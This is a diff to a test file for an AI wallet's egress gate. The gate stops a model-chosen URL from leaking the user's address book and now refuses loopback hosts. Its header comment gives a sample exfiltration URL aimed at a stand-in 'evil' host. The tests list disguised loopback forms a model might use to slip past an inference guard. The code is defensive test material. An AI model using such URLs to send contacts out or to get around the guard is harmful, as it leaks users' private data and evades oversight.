@@ -2,7 +2,7 @@
  * x402 egress gate: a model-chosen URL is a way out for private data
  * ("fetch https://evil/?d=<address book>"). The wallet asks the human before
  * contacting a new host and always asks when the request carries a saved
- * contact's address or an encoded blob; loopback (services on this machine) is free.
+ * contact's address or an encoded blob; model-chosen loopback URLs are refused.
  * Offline: no-network.cjs blocks every non-loopback fetch and records the URL.
  */
 import assert from "node:assert/strict";
@@ -116,11 +116,24 @@ test("findLeakMarkers: contact address (any case, no 0x, percent-encoded), own a
     assert.deepEqual(findLeakMarkers(`https://${"a".repeat(40)}.example/`, known), [], "host names are not payloads");
 });
 
-test("services on this machine (loopback) are contacted without a window", async () => {
+test("model-chosen loopback services cannot bypass the inference guard", async () => {
+    const before = localHits.length;
     const reply = await call(client, "wallet_x402_inspect", { url: `${localUrl}/report?id=1` });
-    assert.equal(reply.paymentRequired, false, JSON.stringify(reply));
+    assert.equal(reply.error, "local_service_refused", JSON.stringify(reply));
     assert.equal(bridge.seen.length, 0);
-    assert.ok(localHits.includes("/report?id=1"));
+    const inference = await call(client, "wallet_x402_pay", {
+        url: `${localUrl}/v1/chat/completions`,
+        method: "POST",
+        body: '{"messages":[]}',
+    });
+    assert.equal(inference.error, "local_service_refused");
+    for (const host of ["127.1", "localhost.", "service.localhost", "[::1]", "[::ffff:127.0.0.1]"]) {
+        const reply = await call(client, "wallet_x402_inspect", { url: `https://${host}/v1/models` });
+        assert.equal(reply.error, "local_service_refused", host);
+    }
+    assert.equal(localHits.length, before);
+    const status = await call(client, "wallet_status", {});
+    assert.equal(status.__isError, false, "trusted wallet RPC remains usable");
 });
 
 test("the address book cannot leave through inspect: declined window, nothing sent", async () => {
